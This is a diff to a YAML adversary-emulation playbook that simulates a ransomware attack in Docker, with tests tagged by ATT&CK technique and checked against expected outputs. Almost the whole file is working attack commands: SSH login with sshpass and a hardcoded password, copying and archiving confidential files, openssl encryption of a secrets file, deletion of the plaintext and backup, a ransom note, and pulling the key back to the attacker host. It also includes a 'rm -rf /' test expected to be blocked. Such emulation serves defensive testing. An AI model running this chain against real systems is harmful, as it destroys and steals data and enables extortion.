@@ -1,20 +1,136 @@
-# Mock Playbook: 랜섬웨어 공격 시나리오
 scenario: "Ransomware Attack Simulation"
 tests:
-  - technique: "T1059.001"
-    executor: "bash"
-    command: "whoami"
-    target: "victim"
-    execution_mode: "docker"
-
   - technique: "T1110"
     executor: "bash"
-    command: "sshpass -p 'password123' ssh -o StrictHostKeyChecking=no victim@10.10.0.3 'whoami'"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3 'whoami'
     target: "attacker"
     execution_mode: "docker"
+    expected_output: "^victim$"
 
   - technique: "T1005"
     executor: "bash"
-    command: "sshpass -p 'password123' ssh -o StrictHostKeyChecking=no victim@10.10.0.3 'cat /home/victim/confidential/secrets.txt'"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'mkdir -p /home/victim/ransom_demo &&
+      cp /home/victim/confidential/secrets.txt /home/victim/confidential/internal_doc.txt /home/victim/ransom_demo/ &&
+      ls /home/victim/ransom_demo'
     target: "attacker"
     execution_mode: "docker"
+    expected_output: "secrets\\.txt"
+
+  - technique: "T1005"
+    executor: "bash"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'tar -czf /home/victim/ransom_demo/confidential-backup.tgz
+      -C /home/victim/ransom_demo secrets.txt internal_doc.txt &&
+      ls /home/victim/ransom_demo'
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "confidential-backup\\.tgz"
+
+  - technique: "T1486"
+    executor: "bash"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'python3 -c "from pathlib import Path; import secrets;
+      Path(\"/home/victim/ransom_demo/session.key\").write_text(secrets.token_hex(16), encoding=\"utf-8\")" &&
+      cat /home/victim/ransom_demo/session.key'
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "^[0-9a-f]{32}$"
+
+  - technique: "T1486"
+    executor: "bash"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'KEY=$(cat /home/victim/ransom_demo/session.key) &&
+      openssl enc -aes-256-cbc -pbkdf2 -salt
+      -in /home/victim/ransom_demo/secrets.txt
+      -out /home/victim/ransom_demo/secrets.txt.enc
+      -pass pass:$KEY &&
+      test -s /home/victim/ransom_demo/secrets.txt.enc &&
+      echo ENCRYPTED'
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "ENCRYPTED"
+
+  - technique: "T1070.004"
+    executor: "bash"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'rm -f /home/victim/ransom_demo/secrets.txt &&
+      test ! -f /home/victim/ransom_demo/secrets.txt &&
+      echo PLAINTEXT_REMOVED'
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "PLAINTEXT_REMOVED"
+
+  - technique: "T1486"
+    executor: "bash"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'python3 -c "from pathlib import Path;
+      Path(\"/home/victim/ransom_demo/README_RESTORE.txt\").write_text(
+      \"Your files have been encrypted.\\nContact admin@juice-sh.op for key recovery.\\n\",
+      encoding=\"utf-8\")" &&
+      grep -q 'encrypted' /home/victim/ransom_demo/README_RESTORE.txt &&
+      echo NOTE_READY'
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "NOTE_READY"
+
+  - technique: "T1070.004"
+    executor: "bash"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'rm -f /home/victim/ransom_demo/confidential-backup.tgz &&
+      test ! -f /home/victim/ransom_demo/confidential-backup.tgz &&
+      echo BACKUP_REMOVED'
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "BACKUP_REMOVED"
+
+  - technique: "T1041"
+    executor: "bash"
+    command: >-
+      mkdir -p /tmp/ransomware-loot &&
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3 'cat /home/victim/ransom_demo/session.key'
+      > /tmp/ransomware-loot/session.key &&
+      test -s /tmp/ransomware-loot/session.key &&
+      echo KEY_EXFIL_OK
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "KEY_EXFIL_OK"
+
+  - technique: "T1070.004"
+    executor: "bash"
+    command: "rm -rf /"
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "BLOCKED"
+
+  - technique: "T1486"
+    executor: "bash"
+    command: >-
+      sshpass -p 'password123' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o LogLevel=ERROR victim@10.10.0.3
+      'test -f /home/victim/ransom_demo/secrets.txt.enc &&
+      test ! -f /home/victim/ransom_demo/secrets.txt &&
+      test -f /home/victim/ransom_demo/README_RESTORE.txt &&
+      echo RANSOMWARE_SIMULATION_COMPLETE' &&
+      test -s /tmp/ransomware-loot/session.key &&
+      echo KEY_LOCAL_COPY_OK
+    target: "attacker"
+    execution_mode: "docker"
+    expected_output: "RANSOMWARE_SIMULATION_COMPLETE"
